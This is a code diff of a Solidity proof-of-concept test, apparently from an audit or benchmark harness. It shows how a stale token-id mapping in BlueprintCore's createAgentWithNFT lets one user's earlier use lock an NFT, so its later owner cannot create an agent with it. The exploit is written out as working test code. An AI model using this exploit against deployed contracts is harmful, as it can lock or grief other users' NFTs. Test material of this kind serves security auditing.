@@ -1,66 +1,55 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-
-contract SimpleNFT_434_L07_r1 {
-    mapping(uint256 => address) public ownerOf;
-
-    function mint(address to, uint256 id) external {
-        ownerOf[id] = to;
-    }
-
-    function transferFrom(address from, address to, uint256 id) external {
-        require(ownerOf[id] == from, "not owner");
-        ownerOf[id] = to;
-    }
-}
+import "../MockERC721.sol";
 
 contract Exploit_434_L07_r1 is ExhibitHarness {
+    MockERC721 nft;
+    address alice;
+    address bob;
+
+    function _setupNft() private {
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        alice = address(0xA11CE1);
+        bob = address(0xB0B);
+        nft.mint(alice, 123);
+        nft.mint(bob, 456);
+    }
+
+    function _data(bytes32 pid, uint256 tokenId) private pure returns (bytes memory) {
+        return abi.encodeCall(
+            BlueprintCore.createAgentWithNFT,
+            (pid, "base64Proposal", address(0), "https://app.crestal.network", tokenId)
+        );
+    }
+
     function exploit() internal override {
+        _setupNft();
+        _victim(bob);
+        _attacker(alice);
+        _protocol(address(blueprint));
         _impact("token_decimals", 18);
 
-        SimpleNFT_434_L07_r1 nft = new SimpleNFT_434_L07_r1();
-        blueprint.setNFTContractAddress(address(nft));
+        bytes32 pidBefore = keccak256("proj-before");
+        bytes32 pidAfter = keccak256("proj-after");
+        bytes32 pidAlice = keccak256("proj-alice");
 
-        address alice = address(0xA11CE1);
-        address bob = address(0xB0B);
-        nft.mint(alice, 123);
-
-        bytes32 pid1 = keccak256("pid1");
-        bytes32 pid2 = keccak256("pid2");
-        string memory prop = "base64Proposal";
-        string memory url = "serverURL";
-
-        // Before: Alice legitimately creates an agent using NFT 123.
-        vm.prank(alice);
-        bool okBefore = _probe(
-            "createAgentWithNFT",
-            address(blueprint),
-            abi.encodeWithSignature(
-                "createAgentWithNFT(bytes32,string,address,string,uint256)",
-                pid1, prop, address(0), url, uint256(123)
-            )
-        );
-        assertTrue(okBefore, "alice create should succeed");
-
-        // Transfer NFT 123 to Bob.
-        vm.prank(alice);
-        nft.transferFrom(alice, bob, 123);
-
-        // Diagnostic: the protocol recognizes Bob as the current NFT owner.
-        assertTrue(blueprint.checkNFTOwnership(address(nft), 123, bob), "bob should own NFT");
-
-        // After: Bob attempts a fresh agent creation with the same NFT.
+        // Before probe: Bob creates an agent with his fresh NFT 456 -> must succeed
         vm.prank(bob);
-        bool okAfter = _probe(
-            "createAgentWithNFT",
-            address(blueprint),
-            abi.encodeWithSignature(
-                "createAgentWithNFT(bytes32,string,address,string,uint256)",
-                pid2, prop, address(0), url, uint256(123)
-            )
-        );
-        assertFalse(okAfter, "bob create should revert due to stale nftTokenIdMap");
+        bool okBefore = _probe("bobCreateAgentWithNFT", address(blueprint), _data(pidBefore, 456));
+        assertTrue(okBefore, "before probe should succeed");
+
+        // Attacker (Alice) uses NFT 123 to create an agent, marking nftTokenIdMap[123] = Pickup
+        vm.prank(alice);
+        blueprint.createAgentWithNFT(pidAlice, "base64Proposal", address(0), "https://app.crestal.network", 123);
+
+        // NFT 123 transferred to Bob on the secondary market (same-block acquisition)
+        nft.mint(bob, 123);
+
+        // After probe: Bob attempts a fresh creation with the transferred NFT 123 -> must revert
+        vm.prank(bob);
+        bool okAfter = _probe("bobCreateAgentWithNFT", address(blueprint), _data(pidAfter, 123));
+        assertFalse(okAfter, "after probe should revert: token id locked");
     }
 }
